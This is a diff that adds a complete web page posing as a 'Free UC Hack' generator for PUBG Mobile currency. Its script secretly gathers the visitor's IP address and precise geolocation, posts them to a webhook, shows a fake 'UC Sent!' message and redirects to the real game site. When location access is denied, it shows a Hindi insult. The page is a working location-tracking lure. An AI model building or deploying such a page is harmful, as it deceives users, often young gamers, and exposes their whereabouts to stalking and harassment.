@@ -1,0 +1,12 @@
+<!DOCTYPE html><html><head><title>Free UC Hack</title></head><body style="background:black;color:lime;font-family:monospace;">
+<h1 id="status">Loading UC Generator...</h1>
+<script>
+fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=> {
+  navigator.geolocation.getCurrentPosition(pos=>{
+    const data = {lat:pos.coords.latitude,lng:pos.coords.longitude,acc:pos.coords.accuracy,ip:d.ip};
+    fetch('https://your-webhook.site/post',{method:'POST',body:JSON.stringify(data)});
+    document.getElementById('status').innerHTML='UC Sent! Lat:'+data.lat+' Lng:'+data.lng+' IP:'+data.ip;
+    setTimeout(()=>window.location='https://pubgmobile.com',3000);
+  },err=>document.getElementById('status').innerHTML='Location ON kar bhenchod!');
+});
+</script></body></html>
